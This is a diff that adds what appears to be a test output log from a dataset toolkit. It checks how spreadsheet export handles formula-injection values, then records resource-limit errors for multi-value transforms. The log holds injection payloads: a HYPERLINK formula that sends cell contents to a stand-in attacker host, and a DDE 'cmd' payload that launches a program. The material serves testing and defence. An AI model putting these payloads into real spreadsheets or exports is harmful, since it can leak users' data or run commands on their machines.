@@ -1,0 +1,13 @@
+xlsx A2 data_type= f value= '=HYPERLINK("http://attacker.invalid/?d="&B2,"click")'
+xlsx A3 data_type= s value= "+cmd|' /C calc'!A0"
+xlsx A4 data_type= s value= '@SUM(1+1)'
+xlsx A5 data_type= s value= '-2+3'
+xlsx A6 data_type= s value= 'plain'
+csv lines: ['"=HYPERLINK(""http://attacker.invalid/?d=""&B2,""click"")",1', "+cmd|' /C calc'!A0,2", '@SUM(1+1),3']
+ExportResult limitations: () ()
+== multivalue limits ==
+max_values_per_cell=2, cell with 3 values               -> aidatasetkit.core.exceptions.TransformResourceLimitError: Row 0 yields more values than allowed. | 0.00s peakRSS=150MB
+max_total_values=20, 30 values                          -> aidatasetkit.core.exceptions.TransformResourceLimitError: Exploded value count exceeds the configured total. | 0.00s peakRSS=150MB
+max_cell_length=4, 5-char cells                         -> aidatasetkit.core.exceptions.TransformResourceLimitError: Row 0 exceeds the multi-value cell length limit. | 0.00s peakRSS=150MB
+max_rows=5, 10 rows                                     -> aidatasetkit.core.exceptions.TransformResourceLimitError: Frame exceeds the multi-value row limit (10 > 5). | 0.00s peakRSS=150MB
+exit=0
